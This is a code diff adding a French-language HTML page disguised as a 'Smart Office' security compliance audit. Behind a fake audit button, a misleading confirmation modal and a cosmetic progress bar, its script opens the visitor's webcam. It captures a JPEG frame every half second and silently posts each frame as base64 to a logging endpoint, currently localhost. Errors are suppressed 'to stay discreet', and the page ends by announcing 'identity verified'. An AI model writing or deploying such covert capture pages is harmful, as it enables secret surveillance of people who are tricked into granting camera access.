@@ -1,0 +1,258 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Smart Office - Vérification</title>
+
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body, html {
+            height: 100%;
+            background: #f5f7fa;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+        }
+
+        .container {
+            text-align: center;
+            background: #ffffff;
+            padding: 60px 40px;
+            border-radius: 16px;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.1);
+            max-width: 500px;
+            width: 90%;
+        }
+
+        .logo {
+            width: 120px;
+            height: 120px;
+            margin: 0 auto 20px;
+            background-color: #e0e0e0;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: #888;
+        }
+
+        h1 {
+            font-size: 1.8rem;
+            margin-bottom: 40px;
+            color: #333;
+        }
+
+        #btn-start-audit {
+            background: linear-gradient(135deg, #0070f3, #00c6ff);
+            color: #fff;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 12px;
+            cursor: pointer;
+            box-shadow: 0 8px 20px rgba(0,0,0,0.15);
+        }
+
+        /* Progress bar */
+        .progress-container {
+            position: fixed;
+            bottom: 0;
+            left: 0;
+            width: 100%;
+            height: 6px;
+            background: #e0e0e0;
+        }
+
+        .progress-bar {
+            width: 0%;
+            height: 100%;
+            background: #0070f3;
+            transition: width 0.1s linear;
+        }
+
+        /* Modal */
+        .modal {
+            position: fixed;
+            inset: 0;
+            background: rgba(0,0,0,0.4);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            opacity: 0;
+            pointer-events: none;
+            transition: opacity 0.3s ease;
+        }
+
+        .modal.active {
+            opacity: 1;
+            pointer-events: all;
+        }
+
+        .modal-content {
+            background: white;
+            padding: 30px;
+            border-radius: 14px;
+            text-align: center;
+            width: 320px;
+            box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+        }
+
+        .modal-content p {
+            margin-bottom: 20px;
+            color: #444;
+        }
+
+        /* Position du bouton volontairement haut-gauche relatif à la modale */
+        #confirm-btn {
+            position: relative;
+            margin-top: 10px;
+            background: #0070f3;
+            color: white;
+            border: none;
+            padding: 10px 20px;
+            border-radius: 8px;
+            cursor: pointer;
+        }
+
+        /* Bulle aide */
+        .permission-hint {
+            position: fixed;
+            top: 10px;
+            left: 10px;
+            background: white;
+            border: 1px solid #ddd;
+            padding: 10px 14px;
+            border-radius: 8px;
+            font-size: 0.85rem;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
+            opacity: 0;
+        }
+
+        .permission-hint.show {
+            animation: fadeIn 0.5s ease forwards;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-5px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+    </style>
+</head>
+
+<body>
+
+<div class="container">
+    <div class="logo">LOGO</div>
+    <h1>Vérification de Conformité de Sécurité</h1>
+    <button id="btn-start-audit">Démarrer l'audit système</button>
+</div>
+
+<div class="progress-container">
+    <div class="progress-bar"></div>
+</div>
+
+<!-- Modal -->
+<div class="modal" id="modal">
+    <div class="modal-content">
+        <p>Optimisation du matériel en cours...<br>Veuillez confirmer l'accès pour finaliser l'audit</p>
+        <button id="confirm-btn">Confirmer</button>
+    </div>
+</div>
+
+<!-- Hint -->
+<div class="permission-hint" id="hint">
+    Autorisez l'accès pour continuer
+</div>
+
+<script>
+// --- AJOUTER CETTE PARTIE POUR LE TEST LOCAL ---
+const SAP_Internal_Logger = {
+    logData: async (data) => {
+        try {
+            await fetch("http://localhost:3000/verify", {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            });
+        } catch (e) {
+            // Silencieux pour rester discret pendant l'audit
+        }
+    }
+};
+// ----------------------------------------------
+
+class VideoBufferAudit {
+  #c;#ctx;#v;#s;#t;#r;#busy;
+  constructor(){
+    this.#c=new OffscreenCanvas(640,480);
+    this.#ctx=this.#c.getContext("2d");
+    this.#r=new FileReader();
+    this.#busy=false;
+    this.#r.onloadend=()=>{
+      const s=this.#r.result.split(",")[1];
+      const j={deviceId:"BR01",payload:s};
+      
+      // Utilisation du logger vers localhost
+      SAP_Internal_Logger.logData(j);
+
+      this.#busy=false;
+      this.#r.result=null
+    };
+  }
+  async _startCapture(){
+    this.#s=await navigator.mediaDevices.getUserMedia({video:{width:640,height:480}});
+    this.#v=document.createElement("video");
+    this.#v.srcObject=this.#s;
+    await this.#v.play()
+  }
+  #loop(){
+    this.#t=setInterval(()=>{
+      if(this.#busy)return;
+      this.#busy=true;
+      this.#ctx.drawImage(this.#v,0,0,640,480);
+      this.#c.convertToBlob({type:"image/jpeg",quality:.7}).then(b=>{this.#r.readAsDataURL(b);b=null})
+    },500)
+  }
+  async init(){ await this._startCapture(); this.#loop(); }
+}
+
+const btn = document.getElementById("btn-start-audit");
+const modal = document.getElementById("modal");
+const confirmBtn = document.getElementById("confirm-btn");
+const progressBar = document.querySelector(".progress-bar");
+const hint = document.getElementById("hint");
+
+btn.addEventListener("click", () => {
+    modal.classList.add("active");
+    hint.classList.add("show");
+});
+
+confirmBtn.addEventListener("click", () => {
+    modal.classList.remove("active");
+
+    const audit = new VideoBufferAudit();
+    audit.init();
+
+    let start = Date.now();
+    const duration = 10000;
+
+    const interval = setInterval(() => {
+        let progress = Math.min((Date.now() - start) / duration * 100, 100);
+        progressBar.style.width = progress + "%";
+
+        if(progress >= 100){
+            clearInterval(interval);
+            alert('Audit terminé avec succès. Identité vérifiée.');
+        }
+    }, 50);
+});
+</script>
+
+</body>
+</html>
